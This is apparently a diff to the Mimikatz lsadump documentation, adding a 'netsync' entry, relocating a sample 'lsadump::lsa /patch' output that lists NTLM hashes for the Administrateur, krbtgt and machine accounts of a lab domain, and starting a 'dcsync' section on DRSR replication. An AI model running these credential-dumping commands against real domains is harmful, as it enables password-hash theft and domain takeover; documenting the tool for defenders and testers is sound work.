@@ -1,4 +1,4 @@
-> Commands: [sam](#sam), [secrets](#secrets), [cache](#cache), [lsa](#lsa), [trust](#trust), [backupkeys](#backupkeys), [rpdata](#rpdata), [dcsync](#dcsync)
+> Commands: [sam](#sam), [secrets](#secrets), [cache](#cache), [lsa](#lsa), [trust](#trust), [backupkeys](#backupkeys), [rpdata](#rpdata), [dcsync](#dcsync), [netsync](#netsync)
 
 ## sam
 This command dumps the Security Account Managers (`SAM`) database. It contains NTLM, and sometimes LM hash, of users passwords.
@@ -104,51 +104,6 @@ ERROR kuhl_m_lsadump_lsa_user ; SamQueryInformationUser c0000003
 ```
 
 ```
-mimikatz # lsadump::lsa /patch
-Domain : CHOCOLATE / S-1-5-21-130452501-2365100805-3685010670
-
-RID  : 000001f4 (500)
-User : Administrateur
-LM   :
-NTLM : cc36cf7a8514893efccd332446158b1a
-
-RID  : 000001f5 (501)
-User : Invité
-LM   :
-NTLM :
-
-RID  : 000001f6 (502)
-User : krbtgt
-LM   :
-NTLM : 310b643c5316c8c3c70a10cfb17e2e31
-
-RID  : 00000452 (1106)
-User : equipement
-LM   :
-NTLM : 57a087d98bfac9df10df27a564b77ad6
-
-RID  : 00000453 (1107)
-User : utilisateur
-LM   :
-NTLM : 8e3a18d453ec2450c321003772d678d5
-
-RID  : 000003e9 (1001)
-User : SRVCHARLY$
-LM   :
-NTLM : cfe67c8e5e5bab99b911302728152ab3
-
-RID  : 00000450 (1104)
-User : WIN81$
-LM   :
-NTLM : ad0344245f24e4927d9480559c7f8842
-
-RID  : 00000451 (1105)
-User : WINXP$
-LM   :
-NTLM : d2624e317aa4d245b7dad2942444d7f7
-```
-
-```
 mimikatz # lsadump::lsa /inject /name:krbtgt
 Domain : CHOCOLATE / S-1-5-21-130452501-2365100805-3685010670
 
@@ -203,3 +158,57 @@ User : krbtgt
       aes128_hmac       (4096) : da3128afc899a298b72d365bd753dbfb
       des_cbc_md5       (4096) : 620eb39e450e6776
 ```
+
+```
+mimikatz # lsadump::lsa /patch
+Domain : CHOCOLATE / S-1-5-21-130452501-2365100805-3685010670
+
+RID  : 000001f4 (500)
+User : Administrateur
+LM   :
+NTLM : cc36cf7a8514893efccd332446158b1a
+
+RID  : 000001f5 (501)
+User : Invité
+LM   :
+NTLM :
+
+RID  : 000001f6 (502)
+User : krbtgt
+LM   :
+NTLM : 310b643c5316c8c3c70a10cfb17e2e31
+
+RID  : 00000452 (1106)
+User : equipement
+LM   :
+NTLM : 57a087d98bfac9df10df27a564b77ad6
+
+RID  : 00000453 (1107)
+User : utilisateur
+LM   :
+NTLM : 8e3a18d453ec2450c321003772d678d5
+
+RID  : 000003e9 (1001)
+User : SRVCHARLY$
+LM   :
+NTLM : cfe67c8e5e5bab99b911302728152ab3
+
+RID  : 00000450 (1104)
+User : WIN81$
+LM   :
+NTLM : ad0344245f24e4927d9480559c7f8842
+
+RID  : 00000451 (1105)
+User : WINXP$
+LM   :
+NTLM : d2624e317aa4d245b7dad2942444d7f7
+```
+
+## dcsync
+This command uses [`DRSR`](https://msdn.microsoft.com/en-us/library/cc228086.aspx) protocol to ask a domain controller to synchronize a specified entry. It's the same protocol that domain controllers are using between them.
+
+It was co-writed with Vincent LE TOUX ( vincent.letoux [at] gmail.com / http://www.mysmartlogon.com )
+
+**Argument:**
+* `/domain` - _optional_ - the FQDN of the domain you want to synchronize (default: _your current domain_)
+* `/dc` - _optional_ - the FQDN of the domain controller you want to synchronize (default: _autodected by the domain name_)
